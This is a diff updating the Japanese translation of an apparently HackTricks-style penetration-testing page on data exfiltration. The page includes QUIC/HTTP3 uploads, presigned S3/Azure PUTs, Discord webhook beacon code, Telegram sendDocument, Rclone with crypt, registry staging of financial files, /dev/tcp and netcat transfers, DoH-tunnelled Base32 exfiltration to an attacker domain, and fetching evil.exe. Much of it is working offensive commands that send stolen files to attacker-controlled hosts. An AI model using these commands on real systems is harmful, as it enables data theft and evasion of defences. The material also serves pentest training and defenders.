@@ -3,17 +3,17 @@
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> `C:\Users\Public` に戦利品をステージングし、正規のバックアップを装って Rclone で持ち出す一連の手順の例については、以下のワークフローを確認してください。
+> `C:\Users\Public`にデータを集約し、正規のバックアップに見せかけてRcloneで持ち出す一連の手順例については、以下のワークフローを確認してください。
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>情報持ち出しに悪用される、一般に許可リストに登録されているドメイン
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>情報の持ち出しに悪用される、一般に許可リストに登録されているドメイン
 
-悪用可能な、一般に許可リストに登録されているドメインを見つけるには、[https://lots-project.com/](https://lots-project.com/) を確認してください。
+悪用可能な、一般に許可リストに登録されているドメインを調べるには[https://lots-project.com/](https://lots-project.com/)を確認してください
 
-## <span class="translation-source-anchor" id="copypaste-base64"></span>Base64のコピー＆ペースト
+## <span class="translation-source-anchor" id="copypaste-base64"></span>コピー\&Base64を貼り付け
 
 **Linux**
 
@@ -60,8 +60,8 @@ Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 ### <span class="translation-source-anchor" id="upload-files"></span>ファイルをアップロード
 
 - [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
-- [**GETとPOST（ヘッダーも）を出力するSimpleHttpServer**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
-- Pythonモジュール [uploadserver](https://pypi.org/project/uploadserver/):
+- [**GETおよびPOST（ヘッダーも含む）を出力するSimpleHttpServer**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
+- Pythonモジュール[uploadserver](https://pypi.org/project/uploadserver/)：
 
 ```bash
 # Listen to files
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-送信トラフィックの制御が従来の **TCP/443** の検査に合わせて調整されている一方で、**UDP/443** に対しては緩やかな場合、**HTTP/3** を強制することで、転送を TLS-over-TCP ではなく **QUIC** 経由に切り替えられます。攻撃者側のエンドポイントは、ネイティブの HTTP/3 サポートを備えている必要があります（たとえば、すでに `Alt-Svc: h3` を通知しているリバースプロキシやアップロードエンドポイント）。
+送信制御が従来型の**TCP/443**検査向けに調整されている一方で、**UDP/443**には寛容な場合、**HTTP/3**を強制することで、転送をTLS-over-TCPではなく**QUIC**経由にできます。攻撃者側のエンドポイントは、ネイティブのHTTP/3に対応している必要があります（たとえば、`Alt-Svc: h3`をすでに通知しているリバースプロキシやアップロードエンドポイント）。
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,13 +135,13 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-2025年の研究論文（QUIC-Exfil）は、QUICの暗号化されたヘッダーと動的なアドレス変更により、ファイアウォールレベルでのデータ流出検知がTLSやDNSベースのチャネルより困難になる可能性があることを明らかにし、サーバー優先アドレス方式を実証しました。この方式では、データ流出をサーバー側の接続移行に見せかけます。<sup>[[9]](#references)</sup>
+2025年の研究論文（QUIC-Exfil）では、QUICの暗号化されたヘッダーと動的なアドレス変更により、ファイアウォールレベルでの持ち出し検知はTLSベースやDNSベースのチャネルよりも困難になる可能性があると報告されており、サーバー優先アドレス方式により、持ち出しをサーバー側の接続移行に見せかける手法も実証されました。<sup>[[9]](#references)</sup>
 
-### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>事前署名済み／委任型オブジェクトストレージへのアップロード
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>事前署名／委任されたオブジェクトストレージへのアップロード
 
-有効期間の短い **署名付きURL** を発行または取得できれば、被害者側で必要なのは通常のHTTPSクライアントだけです。これにより、ホストにクラウドSDKや長期間有効な認証情報をインストールせずに済みます。<sup>[[8]](#references)</sup> また、一般的なオブジェクトストレージのトラフィックに紛れ込ませることもできます。
+短期間有効な**署名付きURL**を生成または入手できれば、被害者側で必要なのは通常のHTTPSクライアントだけです。ホストへのクラウドSDKや長期有効な認証情報のインストールを避けられます。<sup>[[8]](#references)</sup>また、一般的なオブジェクトストレージの通信に紛れ込ませることもできます。
 
-**Linux / macOS（AWS S3の事前署名済み `PUT`）**
+**Linux / macOS（AWS S3の事前署名付き`PUT`）**
 
 ```bash
 curl -X PUT -T loot.7z \
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell（AWS S3 の事前署名付き `PUT`）**
+**Windows PowerShell（AWS S3の事前署名付き`PUT`）**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -166,15 +166,15 @@ curl -X PUT --data-binary @loot.7z \
   'https://acct.blob.core.windows.net/container/loot.7z?<sas>'
 ```
 
-メモ:
-- 事前署名付きURL / SASトークンは通常、**パス**、**HTTPメソッド**、**有効期限**の範囲を指定します。<sup>[[8]](#references)[[10]](#references)</sup>
-- Azure Blob の `Put Blob` では、`x-ms-blob-type: BlockBlob` が必須です。<sup>[[10]](#references)</sup>
-- このパターンは、`curl`、`Invoke-WebRequest`、または生のHTTPS `PUT` を実行できるカスタムインプラントでうまく機能します。
+Notes:
+- 事前署名付きURL／SASトークンでは通常、**パス**、**HTTPメソッド**、**有効期限**が指定されます。<sup>[[8]](#references)[[10]](#references)</sup>
+- Azure Blobの`Put Blob`では、`x-ms-blob-type: BlockBlob`が必須です。<sup>[[10]](#references)</sup>
+- この手法は、`curl`、`Invoke-WebRequest`、またはHTTPSの生の`PUT`リクエストを送信できるカスタムインプラントでうまく機能します。
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) は、`python3 -m http.server` に代わる単一バイナリです。<sup>[[4]](#references)</sup>
-アップロード、ダウンロード、WebDAV、SFTP、SMB、TLS、認証、共有リンク、OOBコラボレーション機能（DNS、SMTP、NTLMハッシュのキャプチャ）をサポートしています。<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs)は、`python3 -m http.server`を単一バイナリに置き換えるツールです。<sup>[[4]](#references)</sup>
+アップロード、ダウンロード、WebDAV、SFTP、SMB、TLS、認証、共有リンク、OOBコラボレーション機能（DNS、SMTP、NTLMハッシュの取得）に対応しています。<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,16 +205,16 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>C2とデータ窃取のためのWebhooks（Discord/Slack/Teams）
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>C2とデータ窃取のためのWebhook（Discord／Slack／Teams）
 
-Webhooksは、JSONと任意のファイルパーツを受け付ける書き込み専用のHTTPSエンドポイントです。信頼されたSaaSドメインへの通信は一般に許可されており、OAuth/APIキーも不要なため、手軽なビーコン送信やデータ窃取に役立ちます。<sup>[[5]](#references)[[6]](#references)</sup>
+Webhookは、JSONや任意のファイル部分を受け付ける書き込み専用のHTTPSエンドポイントです。信頼されたSaaSドメインとして許可されていることが多く、OAuth/APIキーも不要なため、手軽なビーコン送信やデータ窃取に利用できます。<sup>[[5]](#references)[[6]](#references)</sup>
 
-主なポイント:
-- エンドポイント: Discordでは https://discord.com/api/webhooks/<id>/<token> を使用します
-- payload_jsonという名前のパートに {"content":"..."} を含め、任意のファイルパートをfileという名前で追加して、POST multipart/form-dataを送信します。
-- オペレーターのループパターン: 定期的なビーコン送信 -> ディレクトリの偵察 -> 対象を絞ったファイルの窃取 -> 偵察結果のダンプ -> スリープ。HTTP 204 NoContent/200 OKで配信を確認します。
+主な機能:
+- エンドポイント：Discordではhttps://discord.com/api/webhooks/<id>/<token>
+- payload_jsonという名前のパートに{"content":"..."}を含め、任意のファイルパートをfileという名前で付けて、multipart/form-dataでPOSTします。
+- オペレーターのループのパターン：定期的なビーコン送信 -> ディレクトリ調査 -> 対象を絞ったファイル窃取 -> 調査結果のダンプ -> スリープ。HTTP 204 NoContent／200 OKで配信を確認します。
 
-PowerShell PoC（Discord）:
+PowerShellのPoC（Discord）：
 
 ```powershell
 # 1) Configure webhook and optional target file
@@ -284,32 +284,44 @@ while ($true) {
 }
 ```
 
-注:
-- 同様のパターンは、受信 Webhook を使用する他のコラボレーションプラットフォーム（Slack/Teams）にも適用できます。URL と JSON スキーマを適宜調整してください。
-- Discord Desktop のキャッシュアーティファクトと Webhook/API の復元に関する DFIR については、以下の関連ページを参照してください。<sup>[[7]](#references)</sup>
+Notes:
+- 同様の手法は、Slack／Teamsなどのコラボレーションプラットフォームでも、各サービスの受信用Webhookを使って適用できます。それに応じてURLとJSONスキーマを調整してください。
+- Discord DesktopのキャッシュアーティファクトのDFIR、およびWebhook／APIの復元については、以下の関連ページを参照してください。<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>戻りチャネルとしてのレジストリアーティファクト
+## <span class="translation-source-anchor" id="telegram-bot-api-file-upload"></span>Telegram Bot APIによるファイルアップロード
 
-コードがすでにビルドワーカーまたはドキュメントワーカー上で実行されており、パッケージレジストリへの認証が可能な場合、レジストリ自体を戻りチャネルとして利用できます。GemStuffer の例の1つでは、取得した応答ファイルを含む**新しい gem**をビルドし、RubyGems の `/api/v1/gems` を介したプッシュを試みました。もう1つの例では、取得した応答を `README.md` に書き込み、その `.yardopts` ローダーを削除してから、**同じ gem の新しいバージョン**の公開を試みました。これはインストール時のフックとは異なり、有効な公開用認証情報とレジストリへのアウトバウンドアクセスが必要です。<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+ステージングしたファイルをアーカイブし、Bot APIの`sendDocument`メソッドを使ってHTTPS経由でTelegramのチャットに送信できます。引用された事例では、この経路をアーカイブのデータ窃取に利用していました。<sup>[[16]](#references)[[17]](#references)</sup>
 
-2つ目の手法では、レジストリの**Webhook 設定をストレージとして**使用し、アウトバウンドコールバックとしては使用しませんでした。応答を zlib で圧縮し、URL セーフな Base64 エンコードを施してパディングを削除し、最大220文字の番号付き URL セグメントに分割しました。Webhook の管理権限を持つキーを使用すると、`POST /api/v1/web_hooks` は `gem_name` と `url` を受け付け、`GET /api/v1/web_hooks.json` はそのアカウントに保存された URL の一覧を返します。番号付きセグメントと終端マーカーにより、認可された読み手はデータを再構成できます。この例の `example.com` ホストは保存された値の中の単なるプレースホルダーであり、C2 エンドポイントが機能していることや、配信に成功したことを示すものではありません。<sup>[[13]](#references)[[14]](#references)</sup>
+送信側には有効なボットトークンと、ボットが投稿できる送信先チャットが必要です。チャットは`chat_id`として、ローカルアーカイブはmultipart/form-dataの`document`フィールドとして指定します。ホスト型APIでは現在、ドキュメントのサイズは50 MBまでです。JSONの`ok`フィールドを確認して、成功とAPIエラーを区別してください。<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
+
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>返送経路としてのレジストリアーティファクト
+
+ビルドまたはドキュメント生成ワーカー上ですでにコードが実行され、パッケージレジストリへの認証も可能な場合、レジストリ自体を返送経路として利用できます。GemStufferの例では、あるペイロードは取得した応答ファイルを含む**新しいgem**を作成し、RubyGemsの`/api/v1/gems`経由でのプッシュを試みました。別のペイロードは取得した応答を`README.md`に書き込み、`.yardopts`ローダーを削除し、**同じgemの新しいバージョン**の公開を試みました。これはインストール時のフックとは異なり、有効な公開用認証情報と外部レジストリへのアクセスが必要です。<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+
+2つ目の亜種では、レジストリの**Webhook設定をストレージとして利用**し、外向きのコールバックとしては使いませんでした。応答をzlibで圧縮し、URLセーフなBase64でエンコードしてパディングを削除したうえで、最大220文字の番号付きURLセグメントに分割しました。Webhookを管理できる権限を持つキーを使うと、`POST /api/v1/web_hooks`は`gem_name`と`url`を受け付けます。`GET /api/v1/web_hooks.json`は、そのアカウントに保存されたURLの一覧を返します。番号付きセグメントと終了マーカーにより、認可された閲覧者はデータを再構成できます。例にあるホスト名`example.com`は、保存値内の単なるプレースホルダーであり、C2エンドポイントが実際に機能したことや、配信に成功したことを示す証拠ではありません。<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-初期の [YARD `.yardopts` 実行経路](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds)では、レジストリ経由のチャネルは実行後にのみ可能となります。`POST` の成功、または後から読み取り可能になったアーティファクトは別途確認する必要があります。引用されたサンプルが主に示しているのは、公開と登録の試行です。<sup>[[12]](#references)[[13]](#references)</sup>
+最初の[YARDの`.yardopts`実行経路](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds)では、レジストリ経由の通信は実行後に起こり得る選択肢にすぎません。`POST`の成功、または後から読み取り可能な形で生成された成果物は、別途確認する必要があります。引用されたサンプルが主に示しているのは、公開と登録の試みです。<sup>[[12]](#references)[[13]](#references)</sup>
 
-## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>ステージングと返送のための Windows レジストリ値
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>ステージングと結果返送におけるWindowsレジストリ値
 
-Windows ホスト上でコードを実行でき、HKLM キーへの書き込み権限がある場合、個別のファイルではなく `REG_SZ` 値にファイル内容をステージングできます。報告されたワークフローでは、PowerShell が拡張子とサイズに基づいて最大 40 個のファイルを選択し、Base64 エンコードしたうえで、各ファイルの元のパスとエンコードされた内容を `HKLM:\SOFTWARE` 配下の番号付き値に保存しました。また、件数を示す値も書き込みました。これは**ローカルでのステージング**であり、レジストリ自体による持ち出しではありません。この報告では、別途 SMB 経由でのコピーと HTTP アップロードが説明されています。<sup>[[15]](#references)</sup>
+Windowsホストでコードを実行でき、HKLMキーへの書き込み権限がある場合、個別のファイルを使わず、`REG_SZ`値にファイルの内容をステージングできます。報告されたワークフローでは、PowerShellが拡張子とサイズに基づいて最大40個のファイルを選び、Base64でエンコードしたうえで、元のパスとエンコード済みの内容を、`HKLM:\SOFTWARE`配下の番号付き値にそれぞれ保存しました。さらに、件数を示す値も書き込みました。これは**ローカルでのステージング**であり、レジストリ自体による窃取ではありません。報告では、別途SMB経由のコピーとHTTPアップロードについて説明されています。<sup>[[15]](#references)</sup>
 
-同じ報告では、DCOM/CIM 経由で実行され、`HKLM\SOFTWARE\VC31` から結果を返すために Remote Registry を使用した、別個のバックアップ認証情報の試行についても説明されています。その結果は不明でした。以下の簡略化された例は、先行するその返送経路ではなく、財務ファイルをステージングするパターンを示しています。<sup>[[15]](#references)</sup>
+同じ報告では、DCOM/CIM経由で実行され、Remote Registryを使って`HKLM\SOFTWARE\VC31`から結果を返す、バックアップ認証情報を狙った別の試みについても説明されています。結果は不明です。以下の簡略化した例は、先行する結果返送経路ではなく、財務ファイルをステージングするパターンを示しています。<sup>[[15]](#references)</sup>
 
 ```powershell
 $files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
@@ -327,15 +339,15 @@ foreach ($f in $files) {
 New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
 ```
 
-値の名前は任意です。このパターンでは、エンコード後のサイズを確認する**前に**カウンターが増加します。報告されたスクリプトでは、書き込みエラーも無視されていました。そのため、`FINCOUNT` が記録するのは検討対象となったファイルであり、実際に書き込まれた値とは限りません。実際に存在する値を確認してください。<sup>[[15]](#references)</sup> 別の戻り値取得経路については、[ImpacketによるWMI出力の取得](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval)を参照してください。
+値の名前は任意です。このパターンでは、エンコード後のサイズを確認する**前に**カウンターを増やします。報告されたスクリプトは書き込みエラーも抑制していました。したがって、`FINCOUNT`が記録するのは検討対象となったファイルの数であり、値が実際に書き込まれた数とは限りません。どの値が実在するか確認してください。<sup>[[15]](#references)</sup>別の結果返送経路については、[ImpacketによるWMI出力の取得](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval)を参照してください。
 
-## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone（クラウド／オブジェクトストレージへの情報流出）
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone（クラウド／オブジェクトストレージへの窃取）
 
-現代の攻撃者は、**盗み出したデータをローカルに一時保存**してから、[Rclone](https://rclone.org/)を使い、転送を通常のバックアップや同期ジョブに見せかけることがよくあります。実用的なパターンは次のとおりです。
+現在のオペレーターは、まず**窃取データをローカルにステージング**し、その後[Rclone](https://rclone.org/)を使って、通常のバックアップや同期ジョブに見せかけて転送することがよくあります。実用的なパターンは次のとおりです。
 
-1. 通常のリモート（`s3`、`webdav`、`drive`、`mega`、...）
-2. **コンテンツとファイル名をクライアント側で暗号化する**ための`crypt`ラッパー
-3. プロバイダーがオブジェクトサイズを制限している場合、またはより小さな単位でアップロードしたい場合に使う、任意の`chunker`ラッパー
+1. 通常のリモート（`s3`、`webdav`、`drive`、`mega`など）
+2. `crypt`ラッパーを使い、**内容とファイル名をクライアント側で暗号化**する
+3. プロバイダーがオブジェクトサイズを制限している場合や、アップロード単位を小さくしたい場合は、任意で`chunker`ラッパーを追加する
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -354,10 +366,10 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 ```
 
 Notes:
-- `crypt` はファイルの内容と名前の両方を暗号化できます。<sup>[[3]](#references)</sup>
-- `chunker` は大きなファイルを透過的に分割し、ダウンロード時に再構成します。<sup>[[11]](#references)</sup>
-- `rclone.conf` は `crypt` のシークレットを**難読化**した形式で保存しますが、保存時の強力な保護ではありません。<sup>[[3]](#references)</sup> 短期間の操作では、専用の一時設定ファイルを使用し、後で削除することをおすすめします。より長く保持する必要がある場合は、`rclone.conf` をそのままディスク上に置くのではなく、暗号化された設定の取り扱い（`RCLONE_CONFIG_PASS` / `--password-command`）をおすすめします。<sup>[[11]](#references)</sup>
-- 対象がすでに **OneDrive**、**Google Drive**、または **Dropbox** と同期している場合、同期対象ディレクトリに戦利品をコピーすれば、新たな転送バイナリを配置する代わりに、すでに承認済みのクライアントを便乗して利用できます。
+- `crypt`はファイルの内容と名前の両方を暗号化できます。<sup>[[3]](#references)</sup>
+- `chunker`は大きなファイルを透過的に分割し、ダウンロード時に再結合します。<sup>[[11]](#references)</sup>
+- `rclone.conf`では、`crypt`のシークレットは**難読化**された形式で保存されますが、保存時の強力な保護ではありません。<sup>[[3]](#references)</sup>短期間の運用では、専用の一時設定ファイルを使い、終了後に削除してください。より長期間保持する必要がある場合は、暗号化されていない`rclone.conf`をディスク上に置くのではなく、暗号化された設定の取り扱い（`RCLONE_CONFIG_PASS` / `--password-command`）を優先してください。<sup>[[11]](#references)</sup>
+- 転送先ですでに**OneDrive**、**Google Drive**、または**Dropbox**が同期されている場合は、新しい転送用バイナリを配置する代わりに、同期対象のディレクトリへデータをコピーすることで、すでに承認済みのクライアントを利用できます。
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -365,7 +377,7 @@ Notes:
 
 ## FTP
 
-### <span class="translation-source-anchor" id="ftp-server-python"></span>FTPサーバー（python）
+### <span class="translation-source-anchor" id="ftp-server-python"></span>FTPサーバー（Python）
 
 ```bash
 pip3 install pyftpdlib
@@ -399,7 +411,7 @@ chown -R ftpuser:ftpgroup /ftphome/
 /etc/init.d/pure-ftpd restart
 ```
 
-### <span class="translation-source-anchor" id="windows-client"></span>**Windows** クライアント
+### <span class="translation-source-anchor" id="windows-client"></span>**Windows**クライアント
 
 ```bash
 #Work well with python. With pure-ftp use fusr:ftp
@@ -414,7 +426,7 @@ ftp -n -v -s:ftp.txt
 
 ## SMB
 
-サーバーとしての Kali
+サーバーとしてのKali
 
 ```bash
 kali_op1> impacket-smbserver -smb2support kali `pwd` # Share current directory
@@ -423,7 +435,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-または **sambaを使って** SMB共有を作成する：
+または、**sambaを使って**SMB共有を作成します。:
 
 ```bash
 apt-get install samba
@@ -451,7 +463,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-[goshs](https://github.com/patrickhener/goshs) は、SMB 経由でファイルを提供し、接続してきたクライアントから NTLM ハッシュを取得する、単一バイナリで動作する代替ツールです。<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs)は、SMB経由でファイルを提供し、接続してきたクライアントからNTLMハッシュを取得する、単一バイナリの代替ツールです。<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -463,7 +475,7 @@ goshs
 
 ## SCP
 
-攻撃者は SSHd を実行している必要があります。
+攻撃者側でSSHdが実行されている必要があります。
 
 ```bash
 scp <username>@<Attacker_IP>:<directory>/<filename>
@@ -488,14 +500,14 @@ nc -vn <IP> 4444 < exfil_file
 
 ## /dev/tcp
 
-### <span class="translation-source-anchor" id="download-file-from-victim"></span>被害者からファイルをダウンロードする
+### <span class="translation-source-anchor" id="download-file-from-victim"></span>被害者からファイルをダウンロード
 
 ```bash
 nc -lvnp 80 > file #Inside attacker
 cat /path/file > /dev/tcp/10.10.10.10/80 #Inside victim
 ```
 
-### <span class="translation-source-anchor" id="upload-file-to-victim"></span>被害者にファイルをアップロードする
+### <span class="translation-source-anchor" id="upload-file-to-victim"></span>被害者へファイルをアップロード
 
 ```bash
 nc -w5 -lvnp 80 < file_to_send.txt # Inside attacker
@@ -528,7 +540,7 @@ sniff(iface="tun0", prn=process_packet)
 
 ## <span class="translation-source-anchor" id="dns-over-https-doh"></span>HTTPS経由のDNS（DoH）
 
-従来のUDP/53 DNSが通信量の多さから目立ったり、ブロックされたりしていても、外向きのHTTPS通信が広く許可されている場合は、一般的なDNSラベルを使ったデータ窃取のパターンを、公開リゾルバーへの**DoH**リクエスト内に包み込むことができます。各ラベルはDNSの63バイト制限を大幅に下回る長さにし、Base32のようなDNSで安全に使える文字セットを使用してください。
+従来のUDP/53によるDNS通信が目立つ、またはブロックされている一方、外向きのHTTPS通信が広く許可されている場合は、一般的なDNSラベルによる情報流出のパターンを、パブリックリゾルバーへの**DoH**リクエスト内に包み込めます。各ラベルはDNSの63バイト制限を大幅に下回る長さにし、Base32などのDNSで使用可能な文字セットを使ってください。
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -541,13 +553,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-`exf.attacker.tld` の権威 DNS サーバーで、クエリを数値プレフィックス順に並べ替え、Base32 ストリームを再構築します。これにより、従来の UDP/53 DNS ではなく、リゾルバーへの HTTPS 内で転送できます。<sup>[[2]](#references)</sup>
+`exf.attacker.tld`の権威DNSサーバーで、クエリを数値のプレフィックス順に並べ替え、Base32ストリームを復元します。これにより、従来のUDP/53 DNSではなく、リゾルバーへのHTTPS内に通信をとどめられます。<sup>[[2]](#references)</sup>
 
-双方向 DNS トンネル用ツール（`iodine`、`dnscat2` など）の詳細については、[トンネリングのページ](tunneling-and-port-forwarding.md)を確認してください。
+双方向DNSトンネルツール（`iodine`、`dnscat2`など）の詳細については、[トンネリングのページ](tunneling-and-port-forwarding.md)をご覧ください。
 
 ## **SMTP**
 
-SMTP サーバーにデータを送信できる場合は、python でデータを受信するための SMTP を作成できます:
+SMTPサーバーにデータを送信できる場合は、Pythonでデータを受信するSMTPサーバーを作成できます:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -555,15 +567,15 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) は、OOB データ窃取のシナリオでメールのコールバックを受け取るために、簡易 SMTP サーバーをすばやく起動できます。<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs)を使うと、OOBによるデータ流出のシナリオで、メールのコールバックを受信する簡易SMTPサーバーをすぐに起動できます。<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-受信したメールやコールバックは、ターミナル出力に直接表示されます。
-完全なOOBカバレッジを実現するため、DNSコールバックサーバーと組み合わせることができます:
+受信したメールとコールバックは、ターミナルの出力に直接表示されます。
+DNSコールバックサーバーと組み合わせることで、OOB通信を完全にカバーできます:
 
 ```bash
 # DNS + SMTP combined
@@ -572,9 +584,9 @@ goshs -dns -dns-ip 10.10.10.10 -smtp -smtp-domain [REDACTED]
 
 ## TFTP
 
-XP および 2003 ではデフォルトで利用できます（その他の環境では、インストール時に明示的に追加する必要があります）
+XPおよび2003ではデフォルトで利用できます（その他の環境では、インストール時に明示的に追加する必要があります）
 
-Kali で **TFTP サーバーを起動**します:
+Kaliで**TFTPサーバーを起動**します:
 
 ```bash
 #I didn't get this options working and I prefer the python option
@@ -583,14 +595,14 @@ atftpd --daemon --port 69 /tftp
 cp /path/tp/nc.exe /tftp
 ```
 
-**Python製TFTPサーバー:**
+**PythonでTFTPサーバーを起動:**
 
 ```bash
 pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-**被害者**でKaliサーバーに接続します。
+**被害者**側で、Kaliサーバーに接続します:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -598,7 +610,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-PHPのワンライナーでファイルをダウンロードする:
+PHPのワンライナーでファイルをダウンロードします:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -646,7 +658,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-`debug.exe` プログラムでは、バイナリを検査できるだけでなく、**16進数からバイナリを再構築する機能**も利用できます。つまり、バイナリの16進数表現を指定すると、`debug.exe` はバイナリファイルを生成できます。ただし、debug.exe で組み立てられるファイルのサイズは最大64 kbという**制限がある**点に注意してください。<sup>[[1]](#references)</sup>
+`debug.exe`プログラムでは、バイナリを検査できるだけでなく、16進数から**再構築する機能**も備えています。つまり、バイナリの16進数データを渡すと、`debug.exe`でバイナリファイルを生成できます。ただし、debug.exeには**サイズが最大64 KBのファイルしか組み立てられないという制限**がある点に注意してください。<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -654,24 +666,25 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-次に、テキストを Windows シェルにコピーして貼り付けると、nc.exe というファイルが作成されます。
+次に、テキストをWindowsシェルにコピーして貼り付けると、nc.exeというファイルが作成されます。
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
 - [1] [Windowsへのファイル転送](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
-- [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
-- [3] [Rclone `crypt` バックエンド](https://rclone.org/crypt/)
+- [2] [Google Public DNS - DNS-over-HTTPS（DoH）](https://developers.google.com/speed/public-dns/docs/doh)
+- [3] [Rclone `crypt`バックエンド](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
 - [5] [C2としてのDiscordと、キャッシュに残された証拠](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
 - [6] [Discord Webhooks – Webhookの実行](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite（キャッシュパーサー）](https://github.com/jwdfir/discord_cache_parser)
-- [8] [署名付きURLを使用したオブジェクトのアップロード - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: データ窃取攻撃を実行するためのQUICのサーバー優先アドレス機能の悪用](https://arxiv.org/abs/2505.05292)
+- [7] [Discordフォレンジック・スイート（キャッシュ解析ツール）](https://github.com/jwdfir/discord_cache_parser)
+- [8] [署名付きURLを使ったオブジェクトのアップロード - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil：QUICのServer Preferred Address機能を悪用したデータ窃取攻撃](https://arxiv.org/abs/2505.05292)
 - [10] [Put Blob（REST API）- Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
-- [11] [Rcloneドキュメント](https://rclone.org/docs/#configuration-encryption)
+- [11] [Rcloneのドキュメント](https://rclone.org/docs/#configuration-encryption)
 - [12] [RubyHack – RubyGemsとRubyDocの調査](https://www.rubyhack.ai/)
 - [13] [JFrog Security Research – GemStufferの分析](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
-- [14] [RubyGems.org API – gemおよびwebhookのメソッド](https://guides.rubygems.org/rubygems-org-api/)
